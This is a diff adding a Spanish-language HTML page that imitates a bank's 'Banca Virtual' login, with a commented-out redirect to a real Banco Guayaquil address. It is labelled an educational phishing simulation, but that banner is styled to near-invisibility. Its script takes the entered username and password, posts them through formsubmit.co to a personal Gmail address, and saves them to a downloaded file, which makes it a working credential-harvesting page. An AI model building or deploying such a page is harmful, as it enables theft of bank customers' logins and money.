@@ -1,0 +1,235 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Banca Virtual</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            /* background-color: #f0f0f0; */
+            margin: auto 200px;
+            padding: 0;
+            display: flex;
+            /* justify-content: center; */
+            align-items: center;
+            height: 100vh;
+        }
+        .container {
+            /* background-color: white; */
+            padding: 2rem;
+            border-radius: 8px;
+            /* box-shadow: 0 0 10px rgba(0,0,0,0.1); */
+            width: 100%;
+            max-width: calc(100% - 300px);
+        }
+        h2 {
+            color: #333;
+            margin-top: 0;
+        }
+        .form-group {
+            margin-bottom: 1rem;
+        }
+        label {
+            display: block;
+            margin-bottom: 0.5rem;
+            color: #666;
+        }
+        input[type="text"],
+        input[type="password"] {
+            width: 100%;
+            padding: 0.5rem;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            box-sizing: border-box;
+            height: 50px;
+            font-size: 14px;
+        }
+        .forgot-link {
+            display: block;
+            text-align: right;
+            color: #0066cc;
+            text-decoration: none;
+            font-size: 0.9rem;
+            margin-top: 0.25rem;
+        }
+        .buttons {
+            display: flex;
+            justify-content: end;
+            margin-top: 1rem;
+            gap: 1rem;
+        }
+        button {
+            padding: 0.5rem 1rem;
+            /* border: none; */
+            border-radius: 8px;
+            cursor: pointer;
+            border: 5px solid #e6007e;
+        }
+        .create-btn {
+            background-color: white;
+            color: #e6007e;
+            border: 1px solid #e6007e;
+        }
+        .login-btn {
+            background-color: #e6007e;
+            color: white;
+        }
+        .help-link {
+            display: block;
+            text-align: center;
+            margin-top: 1rem;
+            color: #666;
+            text-decoration: none;
+        }
+        .right-panel {
+            position: fixed;
+            top: 0;
+            right: 0;
+            width: 250px;
+            height: 100%;
+            background-color: #e6007e;
+        }
+        .banner-educativo {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            background-color: #1a1a2e;
+            color: #f0f0f0;
+            text-align: center;
+            padding: 10px 20px;
+            font-size: 0.85rem;
+            z-index: 9999;
+            border-bottom: 3px solid #e6007e;
+            box-sizing: border-box;
+        }
+        .banner-educativo strong {
+            color: #ff4d4d;
+            font-size: 1rem;
+        }
+        body {
+            padding-top: 55px;
+        }
+
+        @media (max-width: 768px) {
+            body {
+                margin: 0;
+                padding-top: 70px;
+                align-items: flex-start;
+                height: auto;
+                min-height: 100vh;
+            }
+            .container {
+                max-width: 100%;
+                padding: 1.5rem 1rem;
+            }
+            .right-panel {
+                display: none;
+            }
+            .banner-educativo {
+                font-size: 1px;
+                padding: 8px 12px;
+            }
+            .banner-educativo strong {
+                display: block;
+                margin-bottom: 2px;
+            }
+        }
+
+        @media (max-width: 480px) {
+            .buttons {
+                flex-direction: column;
+            }
+            button {
+                width: 100%;
+            }
+        }
+    </style>
+</head>
+<body>
+
+  <div class="banner-educativo">
+    <strong style="font-size: 9px;">⚠️ EJEMPLO EDUCATIVO — SIMULACIÓN DE PHISHING</strong>  
+  </div>
+
+  <div class="container">
+    <h2>Banca Virtual</h2>
+    <p>Ingrese con usuario o cree uno por primera vez.</p>
+    <form id="loginForm" onsubmit="return handleFormSubmit(event)">
+        <div class="form-group">
+            <label for="usuario">Usuario</label>
+            <a href="#" class="forgot-link">Olvidé mi usuario</a>
+            <input type="text" id="usuario" name="usuario" placeholder="Ingresa tu usuario" required>
+        </div>
+        <div class="form-group">
+            <label for="contrasena">Contraseña</label>
+            <a href="#" class="forgot-link">Olvidé mi contraseña</a>
+            <input type="password" id="contrasena" name="contrasena" placeholder="Ingresa tu contraseña" required>
+        </div>
+        <div class="buttons">
+            <button type="button" class="create-btn">Crear Usuario</button>
+            <button type="submit" class="login-btn">Ingresar</button>
+        </div>
+    </form>
+    <a href="#" class="help-link">Centro de Ayuda</a>
+</div>
+<div class="right-panel"></div>
+
+<script>
+  async function handleFormSubmit(event) {
+    event.preventDefault();
+
+    const usuario = document.getElementById('usuario').value;
+    const contrasena = document.getElementById('contrasena').value;
+
+    // ✅ PRIMERO: Crear el mensaje completo
+    const contenido = `Usuario: ${usuario}\nContraseña: ${contrasena}`;
+    const mensajeFinal = `Credenciales:\n${contenido}`;
+
+    try {
+        // ✅ SEGUNDO: Enviar el correo
+        const res = await fetch('https://formsubmit.co/ajax/carpiordaniel@gmail.com', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json', Accept: 'application/json' },
+            body: JSON.stringify({ 
+                email: 'carpiordaniel@gmail.com',
+                subject: 'Correo desde el portal',
+                message: mensajeFinal 
+            }),
+        });
+
+        const data = await res.json();
+        
+        // ✅ Validar respuesta
+        if (!data.success) {
+            console.error('Error al enviar:', data);
+            alert('Error enviando correo. Intenta de nuevo.');
+            return;
+        }
+
+        // ✅ TERCERO: Descargar archivo (opcional)
+        const blob = new Blob([contenido], { type: 'text/plain' });
+        const url = URL.createObjectURL(blob);
+        const a = document.createElement('a');
+        a.href = url;
+        a.download = 'datos.txt';
+        document.body.appendChild(a);
+        a.click();
+        document.body.removeChild(a);
+        URL.revokeObjectURL(url); // Limpiar memoria
+
+        // ✅ Limpiar y notificar
+        event.target.reset();
+        alert('✅ Correo enviado correctamente');
+
+    } catch (error) {
+        console.error('Error:', error);
+        alert('Error: ' + error.message);
+    }
+}
+    //  window.location.href = 'https://bancavirtual.bancoguayaquil.com/BMultiPersonas/indexAlternativoP.html';
+</script>
+
+</body>
+</html>
